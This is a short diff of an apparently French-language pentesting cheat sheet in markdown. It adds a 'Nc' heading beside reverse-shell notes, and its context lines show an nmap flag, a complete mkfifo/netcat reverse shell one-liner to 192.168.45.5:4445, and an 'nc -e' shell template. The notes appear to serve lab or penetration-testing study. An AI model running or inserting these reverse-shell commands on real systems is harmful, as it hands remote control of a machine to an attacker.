@@ -13,6 +13,8 @@ nmap -Pn <> forcer le scan meme si la cible ne réponds pas au Ping.
 # Shell
 ## ReverseShell
 rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 192.168.45.5 4445 >/tmp/f
+
+### Nc
 nc <IP> <Port> -e <Shell>
 
 ## Shell with Python
